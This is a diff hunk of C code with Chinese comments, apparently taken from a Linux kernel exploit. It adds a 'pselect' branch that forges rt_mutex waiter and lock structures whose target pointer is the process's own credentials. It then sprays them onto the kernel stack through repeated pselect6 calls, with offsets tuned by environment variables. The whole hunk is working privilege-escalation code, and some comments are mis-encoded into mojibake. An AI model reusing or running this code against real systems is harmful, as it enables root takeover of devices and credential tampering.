@@ -2441,6 +2441,49 @@ static void stamp_waiter(void)
     /* 2157/★2190：family/interface 字段已在本函数开头写好，这里不再重复写
      * （重复写会把 STAMP_OFF(W_RIGHT) 的低 2 字节覆盖掉）。 */
     /* â2610: å IP_ADD_MEMBERSHIP å¥ç»ï¼å¦å ip_mc_source() ç´æ¥ -EADDRNOTAVAIL(99) */
+    if (getenv("G12_CLEAN_PS")) {   /* ★A468: pselect 紧凑载体 —— 全部字段落在三块 120B(0x00..0x78) 内
+        * bits=栈基+0x3cd8 ⇒ waiter=bits+0x08(=栈基+0x3ce0，设备实测位置)
+        * waiter 0x08..0x58（tree/pi_tree/task/lock/prio/deadline）
+        * mirror 0x58..0x78（wait_lock/rb_node/leftmost/owner，**全字段用户可控**） */
+        long nfds = 320;
+        size_t szf = (size_t)(((nfds + 63) / 64) * 8);      /* 40 ⇒ 6*40=240 ≤ 256 ⇒ 走栈 */
+        unsigned char *fs = (unsigned char *)calloc(1, szf * 3);
+        uint64_t boff = getenv("G12_BUF_OFF") ? strtoull(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8UL;
+        uint64_t bits = (uint64_t)g_stack_base + boff;
+        uint64_t waiter = bits + 0x08UL;
+        uint64_t lk = bits + 0x58UL;
+        uint64_t target;
+        if (getenv("G12_MC_TASKREL"))
+            target = (uint64_t)g_task + (uint64_t)strtoull(getenv("G12_MC_TASKREL"), NULL, 0);
+        else
+            target = (uint64_t)g_my_cred + 4ULL;
+        if (!fs || !g_task || !g_stack_base) { if (fs) free(fs); g_w_stamped = 1; __sync_synchronize(); return; }
+        *(uint64_t *)(fs + 0x08) = (target - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);
+        *(uint64_t *)(fs + 0x10) = 0;                  /* tree.rb_right */
+        *(uint64_t *)(fs + 0x18) = 0;                  /* tree.rb_left  */
+        *(uint64_t *)(fs + 0x20) = 0;                  /* pi_tree.pc    */
+        *(uint64_t *)(fs + 0x28) = 0;
+        *(uint64_t *)(fs + 0x30) = 0;
+        *(uint64_t *)(fs + 0x38) = (uint64_t)g_task;   /* waiter.task   */
+        *(uint64_t *)(fs + 0x40) = lk;                 /* waiter.lock = mirror */
+        *(uint32_t *)(fs + 0x48) = 110;                /* waiter.prio   */
+        *(uint64_t *)(fs + 0x50) = 0;                  /* waiter.deadline */
+        *(uint64_t *)(fs + 0x58) = 0;                  /* mirror.wait_lock */
+        *(uint64_t *)(fs + 0x60) = waiter;             /* mirror.waiters.rb_node  = waiter */
+        *(uint64_t *)(fs + 0x68) = waiter;             /* mirror.waiters.leftmost = waiter */
+        *(uint64_t *)(fs + 0x70) = (uint64_t)g_task;   /* mirror.owner = g_task (>1) */
+        { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
+        { int k; for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break; }
+        { long rep = getenv("G12_SPRAY_LOOP") ? strtol(getenv("G12_SPRAY_LOOP"), NULL, 0) : 3; long k2;
+          for (k2 = 0; k2 < rep; k2++) {
+              struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
+              long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
+              g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno;
+          } }
+        g_w_stamped = 1; __sync_synchronize();
+        /* 喷涂后绝不能有 syscall（mark/printf 都会覆盖）：由 main 侧读 g_stamp_ret 输出 */
+        for (;;) __asm__ __volatile__("yield" ::: "memory");
+    }
     if (getenv("G12_CLEAN1")) {  /* \u2605A235: \u8bbe\u8ba1\u597d\u7684\u5e72\u51c0\u9000\u51fa\u914d\u65b9 \u2014\u2014 \u8ba9\u94fe\u5728 [12] \u7ed3\u675f\uff08\u4e0d wake\u3001\u4e0d\u52a8 pi_tree\uff09
                                   * lock@buf+0x00(wait_lock/rb_root/leftmost/owner)
                                   * X(fake waiter)@buf+0x30 : prio=50 < waiter 110 \u21d2 \u63d2\u5230 X \u53f3\u4fa7\uff0cleftmost \u4fdd\u6301 X
